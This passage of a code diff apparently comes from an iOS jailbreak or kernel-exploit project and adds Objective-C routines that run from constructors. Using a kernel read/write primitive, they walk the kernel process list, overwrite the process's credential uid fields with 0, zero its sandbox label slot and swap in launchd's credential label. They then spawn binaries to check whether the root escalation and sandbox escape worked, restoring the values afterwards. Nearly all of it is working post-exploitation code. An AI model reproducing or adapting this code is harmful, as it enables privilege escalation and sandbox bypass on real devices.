+                vics[0]=nil;
+                usleep(50000);
+            }
+        }
+    }
+    PLog(@"V122 ALL DONE");
+    UATWriteReport(@"stage3_unpin32.log");
+    exit(0);
+}
+
+static void V122Entry(void)
+{
+    if (getenv("F86V122") == NULL) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"V122 begin pid=%d", getpid());
+            UATWriteReport(@"stage3_unpin32.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"V122 krw_init FAIL %d", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            krw_kread_bulk_session_begin();
+            KRWProcessLayout layout = {0};
+            if (!krw_process_layout(&layout)) exit(2);
+            uint64_t head = 0;
+            if (!KReadRawPtr(layout.allproc + slide, &head)) exit(3);
+            int32_t selfPid = getpid();
+            uint64_t proc = head, selfProc = 0;
+            for (int i = 0; proc && i < 4096; ++i) {
+                int32_t pid = -1;
+                if (!RawRead(proc + layout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                uint64_t nxt = 0; if (!RawRead(proc, &nxt, 8)) break;
+                proc = Canon47(nxt);
+            }
+            if (!selfProc) exit(4);
+            uint64_t procRO=0, task=0, map=0, pmap=0;
+            RawRead(selfProc + layout.procROOffset, &procRO, 8); procRO = Canon47(procRO);
+            RawRead(procRO + 0x8, &task, 8); task = Canon47(task);
+            RawRead(task + 0x28, &map, 8); map = Canon47(map);
+            RawRead(map + 0x58, &pmap, 8); pmap = Canon47(pmap);
+            uint64_t rootVA=0, rootPA=0;
+            RawRead(pmap, &rootVA, 8); RawRead(pmap + 8, &rootPA, 8);
+            uint64_t delta = rootVA - rootPA;
+            uint32_t firstPnum = 0; uint64_t pagesEnd=0, pagesPtr=0;
+            RawRead(0xfffffe0007e80000ULL + slide, &firstPnum, 4);
+            RawRead(0xfffffe0007e80008ULL + slide, &pagesEnd, 8);
+            RawRead(0xfffffe0007e80010ULL + slide, &pagesPtr, 8);
+            PLog(@"V122 delta=%#llx firstPnum=%u pagesPtr=%#llx", delta, firstPnum, pagesPtr);
+            V122RunAll(slide, delta, firstPnum, pagesPtr);
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(141)))
+static void V122Ctor(void){ V122Entry(); }
+
+// ================= UcredSpawn: KRW data-plane root + sandbox label bypass =================
+static void UCSpawnRunOne(const char *tag, const char *path, NSString *outFile)
+{
+    unlink(outFile.fileSystemRepresentation);
+    pid_t pid = -1;
+    posix_spawn_file_actions_t acts;
+    posix_spawn_file_actions_init(&acts);
+    posix_spawn_file_actions_addopen(&acts, STDOUT_FILENO, outFile.fileSystemRepresentation, O_WRONLY|O_CREAT|O_TRUNC, 0644);
+    posix_spawn_file_actions_addopen(&acts, STDERR_FILENO, outFile.fileSystemRepresentation, O_WRONLY|O_CREAT|O_APPEND, 0644);
+    char *av[] = { (char *)path, (char *)"ucredtest", NULL };
+    int rc = posix_spawn(&pid, path, &acts, NULL, av, environ);
+    posix_spawn_file_actions_destroy(&acts);
+    int st = 0; pid_t wp = 0;
+    if (rc == 0 && pid > 0) {
+        for (int i = 0; i < 50; ++i) { wp = waitpid(pid, &st, WNOHANG); if (wp == pid) break; usleep(40000); }
+        if (wp != pid) { kill(pid, SIGKILL); waitpid(pid, &st, 0); }
+    }
+    NSString *out = [NSString stringWithContentsOfFile:outFile encoding:NSUTF8StringEncoding error:nil];
+    if (out.length > 200) out = [out substringToIndex:200];
+    PLog(@"UCSPAWN %-14s %-40s rc=%d (%s) pid=%d wp=%d st=%#x out=[%@]",
+         tag, path, rc, strerror(rc), pid, wp, st, out ?: @"(nil)");
+}
+
+static void UCredSpawnEntry(void)
+{
+    if (getenv("UCRED_SPAWN") == NULL) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"UCSPAWN begin pid=%d uid=%d euid=%d ppid=%d", getpid(), getuid(), geteuid(), getppid());
+            EnsureKernelcache();
+            if (!EnsureKRW()) { PLog(@"UCSPAWN EnsureKRW fail"); exit(2); }
+            KRWInfo info = krw_info();
+            BOOL session = info.bulkReadWindowSize != 0 && krw_kread_bulk_session_begin() == KRWStatusOK;
+            PLog(@"UCSPAWN krw ready slide=%#llx bulk=%d", info.kernelSlide, session);
+            uint64_t slide = info.kernelSlide;
+            KRWProcessLayout layout = {0};
+            if (!krw_process_layout(&layout)) { PLog(@"UCSPAWN layout fail"); exit(3); }
+            uint64_t head = 0;
+            if (!KReadPtr(layout.allproc + slide, &head)) { PLog(@"allproc fail"); exit(4); }
+            uint64_t selfProc = 0, initProc = 0, cur = Strip(head);
+            for (int i = 0; cur && i < 4096; ++i) {
+                int32_t p = -1; KRead(cur + layout.procPidOffset, &p, 4);
+                if (p == getpid()) selfProc = cur;
+                if (p == 1) initProc = cur;
+                uint64_t nxt = 0; if (!KReadPtr(cur, &nxt)) break;
+                cur = Strip(nxt);
+            }
+            PLog(@"UCSPAWN selfProc=%#llx initProc=%#llx offsets pid=%u ro=%u roCred=%u label=%u sb=%u",
+                 selfProc, initProc, layout.procPidOffset, layout.procROOffset, layout.procROCredOffset, layout.credLabelOffset, layout.labelSandboxOffset);
+            if (!selfProc || !initProc) exit(5);
+
+            uint64_t (^getCred)(uint64_t, uint64_t *, uint64_t *) = ^uint64_t(uint64_t proc, uint64_t *labelOut, uint64_t *sbOut) {
+                uint64_t ro=0, cred=0, label=0, sb=0;
+                KReadPtr(proc + layout.procROOffset, &ro);
+                KReadPtr(ro + layout.procROCredOffset, &cred);
+                KReadPtr(cred + layout.credLabelOffset, &label);
+                if (label) KReadPtr(label + layout.labelSandboxOffset, &sb);
+                if (labelOut) *labelOut = Strip(label);
+                if (sbOut) *sbOut = Strip(sb);
+                return Strip(cred);
+            };
+            uint64_t selfLabel=0, selfSb=0, initLabel=0, initSb=0;
+            uint64_t cred = getCred(selfProc, &selfLabel, &selfSb);
+            uint64_t initCred = getCred(initProc, &initLabel, &initSb);
+            PLog(@"UCSPAWN cred=%#llx label=%#llx sb=%#llx | initCred=%#llx initLabel=%#llx",
+                 cred, selfLabel, selfSb, initCred, initLabel);
+
+            uint64_t cwords[18]; memset(cwords, 0, sizeof cwords);
+            KRead(cred, cwords, sizeof cwords);
+            char dbuf[900]; int dn=0; dbuf[0]=0;
+            int uidOff = -1;
+            for (int i = 0; i < 18; ++i) {
+                uint32_t lo = (uint32_t)(cwords[i] & 0xffffffff), hi = (uint32_t)(cwords[i] >> 32);
+                dn += snprintf(dbuf+dn, sizeof(dbuf)-dn, "%x:%llx ", i*8, (unsigned long long)cwords[i]);
+                if (uidOff < 0 && lo == 501) uidOff = i*8;
+            }
+            PLog(@"UCSPAWN cred dump uidOff=%d: %s", uidOff, dbuf);
+            if (uidOff < 0) { PLog(@"UCSPAWN no uid 501"); exit(6); }
+
+            NSString *bundle = NSBundle.mainBundle.bundlePath;
+            NSString *jbtool = [bundle stringByAppendingPathComponent:@"jbtool-dev"];
+            NSString *tmpDir = [NSTemporaryDirectory() stringByAppendingPathComponent:@"ucsp"];
+            [[NSFileManager defaultManager] createDirectoryAtPath:tmpDir withIntermediateDirectories:YES attributes:nil error:nil];
+            struct stat stj; int sst = stat(jbtool.fileSystemRepresentation, &stj);
+            PLog(@"UCSPAWN jbtool stat=%d size=%lld mode=%#o", sst, (long long)stj.st_size, stj.st_mode & 0777);
+
+            UCSpawnRunOne("baseline_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"base_ps"]);
+            UCSpawnRunOne("baseline_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"base_jbt"]);
+
+            // SAFETY write-back
+            uint64_t qOrig = cwords[uidOff/8];
+            int rc0 = krw_kwrite64_exact(cred + uidOff, qOrig);
+            uint64_t rb0 = 0; KRead(cred + uidOff, &rb0, 8);
+            PLog(@"UCSPAWN write-back test cred rc=%d rbOK=%d", rc0, rb0 == qOrig);
+            if (rc0 != 0 || rb0 != qOrig) { PLog(@"UCSPAWN abort: cred write unsafe"); if (session) krw_kread_bulk_session_end(); exit(7); }
+
+            // Test A: zero uid fields (only u32==501, preserve neighbors)
+            for (int k = 0; k < 3; ++k) {
+                int off = uidOff + k*8;
+                uint64_t orig = cwords[off/8];
+                uint32_t lo = (uint32_t)(orig & 0xffffffff), hi = (uint32_t)(orig >> 32);
+                uint64_t nv = ((hi == 501 ? 0 : (uint64_t)hi) << 32) | (lo == 501 ? 0 : (uint64_t)lo);
+                if (nv != orig) krw_kwrite64_exact(cred + off, nv);
+            }
+            PLog(@"UCSPAWN TestA uid0: getuid=%u geteuid=%u", getuid(), geteuid());
+            UCSpawnRunOne("uid0_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"u0_ps"]);
+            UCSpawnRunOne("uid0_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"u0_jbt"]);
+            for (int k = 0; k < 3; ++k) krw_kwrite64_exact(cred + uidOff + k*8, cwords[(uidOff/8) + k]);
+            PLog(@"UCSPAWN TestA restored uid=%u euid=%u", getuid(), geteuid());
+
+            // Test B: zero sandbox slot in label
+            if (selfLabel) {
+                uint64_t lOrig = 0; KRead(selfLabel + layout.labelSandboxOffset, &lOrig, 8);
+                int rcl = krw_kwrite64_exact(selfLabel + layout.labelSandboxOffset, 0);
+                uint64_t lrb = 0; KRead(selfLabel + layout.labelSandboxOffset, &lrb, 8);
+                PLog(@"UCSPAWN TestB sb slot zero rc=%d rb=%#llx (orig=%#llx)", rcl, lrb, lOrig);
+                UCSpawnRunOne("sb0_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"sb0_ps"]);
+                UCSpawnRunOne("sb0_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"sb0_jbt"]);
+                krw_kwrite64_exact(selfLabel + layout.labelSandboxOffset, lOrig);
+                uint64_t lrb2 = 0; KRead(selfLabel + layout.labelSandboxOffset, &lrb2, 8);
+                PLog(@"UCSPAWN TestB restored sb=%#llx", lrb2);
+            }
+
+            // Test C: cr_label -> launchd cr_label (plus uid=0 to test root+launchd label)
+            if (initLabel && initLabel != selfLabel) {
+                int rcc = krw_kwrite64_exact(cred + layout.credLabelOffset, initLabel);
+                uint64_t crb = 0; KRead(cred + layout.credLabelOffset, &crb, 8);
+                PLog(@"UCSPAWN TestC cr_label->initLabel rc=%d rb=%#llx", rcc, crb);
+                UCSpawnRunOne("initlbl_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"il_ps"]);
+                UCSpawnRunOne("initlbl_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"il_jbt"]);
+                // also uid=0 with initLabel
+                for (int k = 0; k < 3; ++k) {
+                    uint64_t orig = cwords[(uidOff/8) + k];
+                    uint32_t lo = (uint32_t)(orig & 0xffffffff), hi = (uint32_t)(orig >> 32);
+                    uint64_t nv = ((hi == 501 ? 0 : (uint64_t)hi) << 32) | (lo == 501 ? 0 : (uint64_t)lo);
+                    if (nv != orig) krw_kwrite64_exact(cred + uidOff + k*8, nv);
+                }
+                UCSpawnRunOne("root_lbl_ps", "/bin/ps", [tmpDir stringByAppendingPathComponent:@"rl_ps"]);
+                UCSpawnRunOne("root_lbl_jbt", jbtool.UTF8String, [tmpDir stringByAppendingPathComponent:@"rl_jbt"]);
+                for (int k = 0; k < 3; ++k) krw_kwrite64_exact(cred + uidOff + k*8, cwords[(uidOff/8) + k]);
+                krw_kwrite64_exact(cred + layout.credLabelOffset, selfLabel);
+                uint64_t crb2 = 0; KRead(cred + layout.credLabelOffset, &crb2, 8);
+                PLog(@"UCSPAWN TestC restored cr_label ok=%d uid=%u", crb2 == selfLabel, getuid());
+            }
+
+            if (session) krw_kread_bulk_session_end();
+            PLog(@"UCSPAWN ALL DONE");
+            UATWriteReport(@"stage3_unpin32.log");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(142)))
+static void UCredSpawnCtor(void){ UCredSpawnEntry(); }
